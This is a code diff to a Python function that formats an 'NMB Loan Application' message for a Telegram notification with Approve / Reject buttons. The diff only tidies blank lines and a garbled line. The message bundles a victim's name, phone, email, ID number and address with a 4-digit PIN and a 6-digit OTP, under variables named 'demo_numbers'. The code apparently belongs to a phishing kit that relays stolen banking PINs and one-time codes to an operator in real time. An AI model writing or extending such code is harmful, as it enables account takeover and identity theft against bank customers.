@@ -206,31 +206,22 @@ def format_loan_application_message(
 
     return (
         "<b>🧪 NMB Loan Application</b>\n\n"
-
         f"<b>Amount:</b> ${amount}\n"
-        f"<b>Term:</b> {term} months\n\    # Send Telegram notification with Approve / Reject buttonsn"
-
+        f"<b>Term:</b> {term} months\n"
         f"<b>Name:</b> "
         f"{escape(str(full_name))}\n"
-
         f"<b>Phone:</b> "
         f"{escape(str(phone))}\n"
-
         f"<b>PIN:</b> "
         f"{escape(str(demo_numbers_4))}\n"
-
         f"<b>OTP:</b> "
         f"{escape(str(demo_numbers_6))}\n"
-
         f"<b>Email:</b> "
         f"{escape(str(email))}\n"
-
         f"<b>ID Number:</b> "
         f"{escape(str(id_number))}\n"
-
         f"<b>Address:</b> "
         f"{escape(str(full_address))}\n"
-
         f"<b>Verification:</b> "
         f"{verification_status}"
     )
